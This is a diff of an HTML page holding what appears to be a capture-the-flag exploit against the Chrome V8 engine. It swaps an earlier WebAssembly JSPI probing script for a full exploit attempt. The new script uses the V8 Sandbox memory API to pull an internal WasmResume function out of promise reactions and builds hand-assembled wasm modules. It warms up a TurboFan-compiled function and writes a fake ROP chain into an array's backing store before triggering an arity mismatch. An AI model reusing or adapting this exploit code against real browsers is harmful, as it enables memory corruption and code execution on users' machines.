@@ -1,129 +1,125 @@
-<!DOCTYPE html>
-<html>
-<head><meta charset="utf-8"><title>x</title></head>
-<body>
-<script>
-'use strict';
-// Deep probe: what exactly is available in Chrome 150 CTF?
-// Looking for any path to WasmResume or controllable crash
-
+<!DOCTYPE html><html><body><script>
+"use strict";
 (async () => {
-const out = [];
-function log(s) { out.push(s); console.log(s); }
-
-// Check all WebAssembly methods
-const waKeys = Object.getOwnPropertyNames(WebAssembly);
-log('[WA] keys: ' + waKeys.join(','));
-
-// Check if any WA methods give us function refs
-if (WebAssembly.promising) log('[WA] promising type: ' + typeof WebAssembly.promising);
-if (WebAssembly.Suspending) log('[WA] Suspending type: ' + typeof WebAssembly.Suspending);
-
-// Corrected fiber B bytes
-const bbBytes = new Uint8Array([
-  0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
-  0x01,0x04,0x01,0x60,0x00,0x00,
-  0x02,0x07,0x01,0x01,0x6d,0x01,0x73,0x00,0x00,
-  0x03,0x02,0x01,0x00,
-  0x07,0x05,0x01,0x01,0x66,0x00,0x01,
-  0x0a,0x08,0x01,0x06,0x00,0x10,0x00,0x10,0x00,0x0b,
-]);
-
-// Try native Promise path and check properties
-let resolver;
-const nativeP = new Promise(r => { resolver = r; });
-function bsuspendNative() { return nativeP; }
-
-const modB = new WebAssembly.Module(bbBytes);
-const instB = new WebAssembly.Instance(modB, {m:{s: new WebAssembly.Suspending(bsuspendNative)}});
-const promisingB = WebAssembly.promising(instB.exports.f);
-log('[PROP] promisingB.length = ' + promisingB.length);
-log('[PROP] promisingB.name = "' + promisingB.name + '"');
-
-// Try subclassing Promise to intercept attachment
-let interceptedFn = null;
-class TrackedPromise extends Promise {
-  then(onFulfilled, onRejected) {
-    if (onFulfilled && !interceptedFn) {
-      interceptedFn = onFulfilled;
-      log('[SUB] then intercepted! length=' + onFulfilled.length + ' name="' + onFulfilled.name + '"');
-    }
-    return super.then(onFulfilled, onRejected);
-  }
-}
-
-let trackedResolver;
-const trackedP = new TrackedPromise(r => { trackedResolver = r; });
-function bsuspendTracked() { return trackedP; }
-const instTracked = new WebAssembly.Instance(modB, {m:{s: new WebAssembly.Suspending(bsuspendTracked)}});
-WebAssembly.promising(instTracked.exports.f)();
-
-await Promise.resolve(); await Promise.resolve();
-
-if (interceptedFn) {
-  log('[SUB] interceptedFn.length = ' + interceptedFn.length);
-  log('[SUB] interceptedFn.name = "' + interceptedFn.name + '"');
-  log('[SUB] native = ' + /\[native code\]/.test(interceptedFn.toString()));
-  // If length=0, it's WasmResume!
-  log('[SUB] IS_WASM_RESUME = ' + (interceptedFn.length === 0));
-} else {
-  log('[SUB] then was NOT called through JS prototype');
-}
-
-// Also check: override Promise.prototype.then globally
-const origThen = Promise.prototype.then;
-let globalIntercepted = null;
-Promise.prototype.then = function(onF, onR) {
-  if (onF && onF.length === 0 && !globalIntercepted) {
-    globalIntercepted = onF;
-    log('[GLOBAL] Intercepted length=0 fn: name="' + onF.name + '"');
-  }
-  return origThen.call(this, onF, onR);
-};
-
-// Launch another fiber
-function bsuspend2() { return new Promise(() => {}); }
-const inst2 = new WebAssembly.Instance(modB, {m:{s: new WebAssembly.Suspending(bsuspend2)}});
-WebAssembly.promising(inst2.exports.f)();
-await Promise.resolve(); await Promise.resolve();
-Promise.prototype.then = origThen; // restore
-
-if (globalIntercepted) {
-  log('[GLOBAL] Found length=0 fn! name="' + globalIntercepted.name + '"');
-} else {
-  log('[GLOBAL] No length=0 fn intercepted via Promise.prototype.then');
-}
-
-// Check WebAssembly.Exception, Tag for any useful primitives
-log('[WA2] Exception: ' + typeof WebAssembly.Exception);
-log('[WA2] Tag: ' + typeof WebAssembly.Tag);
-
-// Check if we can use Proxy on returned value from promising
-const rawExport = instB.exports.f;
-log('[RAW] rawExport.length = ' + rawExport.length);
-log('[RAW] rawExport constructor = ' + rawExport.constructor.name);
-
-// Try calling resolver() from a function stage() compiled by TurboFan
-// to see if resolver has any interesting calling convention
-function stage(f, bad, vals) {
-  const x = vals[0];
-  if (bad) f(); else f(1);
-  return x;
-}
-const dummy = new Float64Array([1.0]);
-for (let i = 0; i < 1000; ++i) stage(Math.sin, !!(i&1), dummy);
-log('[STAGE] warmed up');
-
-// Call resolver (length=1) with 0 args from TurboFan stage
 try {
-  stage(resolver, true, dummy);
-  log('[STAGE] resolver() ok');
-} catch(e) {
-  log('[STAGE] resolver() threw: ' + e.message);
-}
+  if (typeof Sandbox === "undefined") throw new Error("no_sandbox");
 
-log('[DONE]');
+  const mem = new DataView(new Sandbox.MemoryView(0, 0x100000000));
+  const kTag = 1;
+
+  let kReactionsOff = 12, kFulfillOff = 16;
+  try {
+    if (Sandbox.getInstanceTypeIdFor && Sandbox.getFieldOffset) {
+      const jpt = Sandbox.getInstanceTypeIdFor('JS_PROMISE_TYPE');
+      const prt = Sandbox.getInstanceTypeIdFor('PROMISE_REACTION');
+      kReactionsOff = Sandbox.getFieldOffset(jpt, 'reactions_or_result');
+      kFulfillOff   = Sandbox.getFieldOffset(prt, 'fulfill_handler');
+    }
+  } catch(e) {}
+
+  function getPtr(obj) { return Sandbox.getAddressOf(obj) + kTag; }
+  function getField(tagged, off) { return mem.getUint32(tagged + off - kTag, true); }
+  function get_resume(p) {
+    const pp = getPtr(p);
+    const reaction = getField(pp, kReactionsOff);
+    return Sandbox.getObjectAt(getField(reaction, kFulfillOff));
+  }
+
+  // bb module: calls bsuspend twice, exports "f"
+  const bbBytes = new Uint8Array([
+    0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
+    0x01,0x04,0x01, 0x60,0x00,0x00,
+    0x02,0x07,0x01, 0x01,0x6d,0x01,0x73,0x00,0x00,
+    0x03,0x02,0x01,0x00,
+    0x07,0x05,0x01, 0x01,0x66,0x00,0x01,
+    0x0a,0x08,0x01, 0x06,0x00,0x10,0x00,0x10,0x00,0x0b,
+  ]);
+
+  // ab module: asuspend(r_v), sink(v_r), warmSink(v_r), keepSuspended(v_v)
+  // f: call asuspend, call sink, call keepSuspended
+  // warm: local.get 0, call warmSink
+  const abBytes = new Uint8Array([
+    0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
+    // type section: () -> externref, externref -> (), () -> ()
+    0x01,0x0c,0x03,
+      0x60,0x00,0x01,0x6f,
+      0x60,0x01,0x6f,0x00,
+      0x60,0x00,0x00,
+    // imports: m.s(type0), m.i(type1), m.w(type1), m.t(type2)
+    0x02,0x19,0x04,
+      0x01,0x6d,0x01,0x73,0x00,0x00,
+      0x01,0x6d,0x01,0x69,0x00,0x01,
+      0x01,0x6d,0x01,0x77,0x00,0x01,
+      0x01,0x6d,0x01,0x74,0x00,0x02,
+    // funcs: f(type2), warm(type1)
+    0x03,0x03,0x02, 0x02,0x01,
+    // exports: "f"->4, "warm"->5
+    0x07,0x0c,0x02,
+      0x01,0x66,0x00,0x04,
+      0x04,0x77,0x61,0x72,0x6d,0x00,0x05,
+    // code: f=[call0,call1,call3], warm=[local.get0,call2]
+    0x0a,0x11,0x02,
+      0x08,0x00, 0x10,0x00,0x10,0x01,0x10,0x03,0x0b,
+      0x06,0x00, 0x20,0x00,0x10,0x02,0x0b,
+  ]);
+
+  let bp = [];
+  function bsuspend() { const p = new Promise(()=>{}); bp.push(p); return p; }
+  const bbMod = new WebAssembly.Module(bbBytes);
+  const bbInst = new WebAssembly.Instance(bbMod, {m:{s: new WebAssembly.Suspending(bsuspend)}});
+  WebAssembly.promising(bbInst.exports.f)();
+  const resumeB = get_resume(bp[0]);
+
+  let ap = [];
+  function asuspend() { const p = new Promise(()=>{}); ap.push(p); return p; }
+  let carrier, armed = false;
+  function sink(x) {
+    if (!armed) return;
+    resumeB();
+    resumeB.call(carrier, x, x, x, x, x, x, x, x, x);
+  }
+
+  const abMod = new WebAssembly.Module(abBytes);
+  const abInst = new WebAssembly.Instance(abMod, {m:{
+    s: new WebAssembly.Suspending(asuspend),
+    i: sink,
+    w: (x) => {},
+    t: new WebAssembly.Suspending(asuspend),
+  }});
+  const ai = abInst.exports;
+
+  for (let i = 0; i < 1001; ++i) ai.warm({safe:true});
+  armed = true;
+  WebAssembly.promising(ai.f)();
+  const resumeA = get_resume(ap[0]);
+
+  function stage(f, bad, values) {
+    const x = values[0]; if (bad) f(); else f(1); return x;
+  }
+  function a(x){} function b(x){} function c(x){} function d(x){} function e(x){}
+  const targets = [a,b,c,d,e];
+  const benign = new Float64Array(1);
+  for (let i = 0; i < 1000; ++i) stage(targets[i%5], !!(i&1), benign);
+  stage(a, false, benign);
+
+  const names = Sandbox.getBuiltinNames();
+  const pushIdx = names.indexOf('ArrayPrototypePush');
+  const pushCode = (Sandbox.getBuiltinCode(pushIdx) - 1) >>> 0;
+  const pushEntry = mem.getBigUint64(pushCode + 24, true);
+
+  const backing = new Array(128).fill(1.1);
+  const elements = Sandbox.readObjectField(backing, 'elements') >>> 0;
+  carrier = Sandbox.getObjectAt(elements);
+  const rop = getPtr(carrier);
+  mem.setBigUint64(rop, pushEntry, true);
+  mem.setBigUint64(rop + 8, 0x414243444546n, true);
+  mem.setBigUint64(rop + 16, 0x414243444547n, true);
+
+  const raw = new BigUint64Array(1);
+  const values = new Float64Array(raw.buffer);
+  raw[0] = 0x414243444546n;
+  stage(resumeA, true, values);
+
+} catch(e) {}
 })();
-</script>
-</body>
-</html>
+</script></body></html>
